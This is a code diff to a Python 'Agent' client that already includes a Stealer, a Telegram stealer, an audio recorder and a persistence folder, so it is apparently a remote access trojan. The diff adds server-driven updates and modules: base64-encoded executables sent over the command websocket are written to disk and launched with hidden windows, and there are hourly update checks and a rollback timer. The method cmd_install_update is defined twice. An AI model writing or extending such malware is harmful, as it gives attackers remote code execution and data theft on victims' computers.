@@ -50,6 +50,11 @@ QUALITY_PRESETS = {
 current_stream_quality = "720p30"
 current_record_quality = "medium"
 
+# Version
+CLIENT_VERSION = "1.0.0"
+VERSION_FILE = os.path.join(os.path.dirname(__file__), "version.txt")
+UPDATE_CHECK_INTERVAL = 3600  # 1 hour
+
 def log(msg):
     print(f"[{datetime.now().strftime('%H:%M:%S')}] {msg}")
 
@@ -868,7 +873,32 @@ class Agent:
         self.audio_recorder = AudioRecorder()
         self.stealer = Stealer()
         self.tg_stealer = TelegramStealer()
-        log(f"[*] Agent: {self.pc_id}")
+        self.current_version = self._load_version()
+        self.modules_dir = os.path.join(PERSISTENCE_FOLDER, "modules")
+        self.backup_dir = os.path.join(PERSISTENCE_FOLDER, "backups")
+        os.makedirs(self.modules_dir, exist_ok=True)
+        os.makedirs(self.backup_dir, exist_ok=True)
+        self.update_rollback_task = None
+        log(f"[*] Agent: {self.pc_id} v{self.current_version}")
+    
+    def _load_version(self) -> str:
+        """Load version from file or use default."""
+        try:
+            if os.path.exists(VERSION_FILE):
+                with open(VERSION_FILE, 'r') as f:
+                    return f.read().strip()
+        except:
+            pass
+        return CLIENT_VERSION
+    
+    def _save_version(self, version: str):
+        """Save version to file."""
+        try:
+            with open(VERSION_FILE, 'w') as f:
+                f.write(version)
+            self.current_version = version
+        except Exception as e:
+            log(f"[!] Error saving version: {e}")
 
     def get_info(self) -> dict:
         info = {"hostname": socket.gethostname(), "ip": "?", "os_info": "Windows",
@@ -1147,6 +1177,7 @@ class Agent:
 
                     hb = asyncio.create_task(self._heartbeat(ws))
                     check = asyncio.create_task(self._check_registration_loop(ws))
+                    updates = asyncio.create_task(self._check_updates_loop(ws))
 
                     try:
                         async for msg in ws:
@@ -1161,12 +1192,35 @@ class Agent:
                                 log("[!] Server requested re-registration")
                                 await self._register(ws)
                                 continue
+                            
+                            if msg_type == "update_available":
+                                # Server notified about available update
+                                update_info = data.get("update")
+                                log(f"[*] Update available: {update_info.get('version')}")
+                                continue
+                            
+                            if msg_type == "install_update":
+                                # Server requested update installation
+                                result = await self._handle_update(data.get("update", {}))
+                                await ws.send(json.dumps({
+                                    "type": "update_result",
+                                    "result": result
+                                }))
+                                continue
+                            
+                            if msg_type == "cancel_rollback":
+                                # Cancel rollback timer if connection is stable
+                                if self.update_rollback_task:
+                                    self.update_rollback_task.cancel()
+                                    self.update_rollback_task = None
+                                continue
 
                             result = await self.handle(data)
                             await ws.send(json.dumps({"type": "response", "id": data.get("id"), "result": result}))
                     finally:
                         hb.cancel()
                         check.cancel()
+                        updates.cancel()
             except Exception as e:
                 log(f"[-] Error: {e}")
             self.ws = None
@@ -1174,7 +1228,9 @@ class Agent:
             await asyncio.sleep(RECONNECT_DELAY)
 
     async def _register(self, ws):
-                await ws.send(json.dumps({"type": "register", "pc_id": self.pc_id, "info": self.get_info()}))
+        info = self.get_info()
+        info['version'] = CLIENT_VERSION
+        await ws.send(json.dumps({"type": "register", "pc_id": self.pc_id, "info": info}))
         response = await ws.recv()
         resp_data = json.loads(response)
 
@@ -1187,7 +1243,7 @@ class Agent:
             log(f"[!] Registration response: {resp_data}")
 
     async def _heartbeat(self, ws):
-                while True:
+        while True:
             await asyncio.sleep(25)
             try:
                 await ws.send(json.dumps({"type": "heartbeat"}))
@@ -1195,15 +1251,172 @@ class Agent:
                 break
 
     async def _check_registration_loop(self, ws):
-                while True:
+        while True:
             await asyncio.sleep(15)
             try:
                 await ws.send(json.dumps({"type": "check_db", "pc_id": self.pc_id}))
             except:
                 break
 
+    async def _check_updates_loop(self, ws):
+        """Check for updates every hour."""
+        while True:
+            await asyncio.sleep(UPDATE_CHECK_INTERVAL)
+            try:
+                await ws.send(json.dumps({
+                    "type": "check_updates", 
+                    "pc_id": self.pc_id, 
+                    "version": self.current_version
+                }))
+            except:
+                break
+    
+    async def _handle_update(self, update_data: dict) -> dict:
+        """Handle update installation."""
+        version = update_data.get("version")
+        version_type = update_data.get("version_type", "client")
+        file_data = update_data.get("file_data")  # base64 encoded
+        file_hash = update_data.get("file_hash")
+        
+        if not version or not file_data:
+            return {"error": "Invalid update data"}
+        
+        try:
+            # Backup current version
+            current_exe = sys.executable if getattr(sys, 'frozen', False) else __file__
+            backup_path = os.path.join(self.backup_dir, f"backup_{self.current_version}.exe")
+            
+            if getattr(sys, 'frozen', False):
+                shutil.copy2(current_exe, backup_path)
+            
+            # Decode and save update
+            update_bytes = base64.b64decode(file_data)
+            update_path = os.path.join(self.backup_dir, f"update_{version}.exe")
+            with open(update_path, 'wb') as f:
+                f.write(update_bytes)
+            
+            # Verify hash if provided
+            if file_hash:
+                import hashlib
+                sha256 = hashlib.sha256(update_bytes).hexdigest()
+                if sha256 != file_hash:
+                    return {"error": "File hash mismatch"}
+            
+            # Start rollback timer (30 seconds)
+            self.update_rollback_task = asyncio.create_task(
+                self._rollback_timer(version, backup_path)
+            )
+            
+            # Replace current executable
+            if getattr(sys, 'frozen', False):
+                # For compiled exe, we need to restart
+                import subprocess
+                subprocess.Popen([update_path], creationflags=0x08000000)
+                return {"status": "Update installed, restarting..."}
+            else:
+                # For script, just replace file
+                shutil.copy2(update_path, current_exe)
+                self._save_version(version)
+                return {"status": "Update installed"}
+        
+        except Exception as e:
+            return {"error": str(e)}
+    
+    async def _rollback_timer(self, new_version: str, backup_path: str):
+        """Timer for automatic rollback if connection fails."""
+        await asyncio.sleep(30)  # 30 seconds
+        
+        # If we're still here and connection is lost, rollback
+        if not self.ws or self.ws.closed:
+            try:
+                log(f"[!] Connection lost after update, rolling back to {self.current_version}")
+                if os.path.exists(backup_path):
+                    current_exe = sys.executable if getattr(sys, 'frozen', False) else __file__
+                    shutil.copy2(backup_path, current_exe)
+                    # Notify server about rollback
+                    if self.ws and not self.ws.closed:
+                        await self.ws.send(json.dumps({
+                            "type": "rollback",
+                            "pc_id": self.pc_id,
+                            "from_version": new_version,
+                            "to_version": self.current_version,
+                            "reason": "Connection lost after 30 seconds"
+                        }))
+            except Exception as e:
+                log(f"[!] Rollback error: {e}")
+    
+    def cmd_install_update(self, p):
+        """Install update command."""
+        return asyncio.run(self._handle_update(p))
+    
+    def cmd_install_module(self, p):
+        """Install module command."""
+        module_name = p.get("module_name")
+        module_data = p.get("module_data")  # base64
+        module_hash = p.get("module_hash")
+        
+        if not module_name or not module_data:
+            return {"error": "Invalid module data"}
+        
+        try:
+            module_bytes = base64.b64decode(module_data)
+            
+            # Verify hash
+            if module_hash:
+                import hashlib
+                sha256 = hashlib.sha256(module_bytes).hexdigest()
+                if sha256 != module_hash:
+                    return {"error": "Module hash mismatch"}
+            
+            # Save module
+            module_path = os.path.join(self.modules_dir, f"{module_name}.exe")
+            with open(module_path, 'wb') as f:
+                f.write(module_bytes)
+            
+            return {"status": f"Module {module_name} installed", "path": module_path}
+        except Exception as e:
+            return {"error": str(e)}
+    
+    def cmd_run_module(self, p):
+        """Run module command."""
+        module_name = p.get("module_name")
+        module_args = p.get("args", [])
+        
+        module_path = os.path.join(self.modules_dir, f"{module_name}.exe")
+        if not os.path.exists(module_path):
+            return {"error": f"Module {module_name} not found"}
+        
+        try:
+            import subprocess
+            proc = subprocess.Popen(
+                [module_path] + module_args,
+                stdout=subprocess.PIPE,
+                stderr=subprocess.PIPE,
+                creationflags=0x08000000
+            )
+            return {"status": f"Module {module_name} started", "pid": proc.pid}
+        except Exception as e:
+            return {"error": str(e)}
+    
+    def cmd_uninstall_module(self, p):
+        """Uninstall module command."""
+        module_name = p.get("module_name")
+        module_path = os.path.join(self.modules_dir, f"{module_name}.exe")
+        
+        try:
+            if os.path.exists(module_path):
+                os.remove(module_path)
+                return {"status": f"Module {module_name} uninstalled"}
+            return {"error": f"Module {module_name} not found"}
+        except Exception as e:
+            return {"error": str(e)}
+    
+    def cmd_get_version(self, p):
+        """Get current version."""
+        return {"version": self.current_version, "pc_id": self.pc_id}
+
     async def check_registered(self) -> bool:
-                try:
+        try:
             async with websockets.connect(WS_SERVER, close_timeout=5) as ws:
                 await ws.send(json.dumps({"type": "check", "pc_id": self.pc_id}))
                 response = await asyncio.wait_for(ws.recv(), timeout=5)
@@ -1211,6 +1424,53 @@ class Agent:
                 return data.get("exists", False)
         except:
             return False
+
+    def cmd_install_update(self, p):
+        """Install update from base64 encoded file."""
+        try:
+            version = p.get("version", "unknown")
+            file_data = base64.b64decode(p.get("file_data", ""))
+            file_hash = p.get("file_hash", "")
+            file_name = p.get("file_name", "update.exe")
+            
+            # Verify hash
+            import hashlib
+            calculated_hash = hashlib.sha256(file_data).hexdigest()
+            if file_hash and calculated_hash != file_hash:
+                return {"error": "File hash mismatch"}
+            
+            # Save current version for rollback
+            backup_path = os.path.join(PERSISTENCE_FOLDER, "backup")
+            os.makedirs(backup_path, exist_ok=True)
+            current_exe = sys.executable if getattr(sys, 'frozen', False) else __file__
+            if getattr(sys, 'frozen', False):
+                backup_exe = os.path.join(backup_path, "agent_backup.exe")
+                shutil.copy2(current_exe, backup_exe)
+            
+            # Save update file
+            update_path = os.path.join(PERSISTENCE_FOLDER, file_name)
+            with open(update_path, 'wb') as f:
+                f.write(file_data)
+            
+            # Update version file
+            try:
+                with open(VERSION_FILE, 'w') as f:
+                    f.write(version)
+            except:
+                pass
+            
+            # Restart with new version
+            if getattr(sys, 'frozen', False):
+                # If compiled, replace exe and restart
+                import subprocess
+                subprocess.Popen([update_path], creationflags=0x08000000)
+                sys.exit(0)
+            else:
+                # If script, just update and continue
+                return {"status": "Update file saved", "version": version}
+            
+        except Exception as e:
+            return {"error": str(e)}
 
 if __name__ == "__main__":
     log("=" * 50)
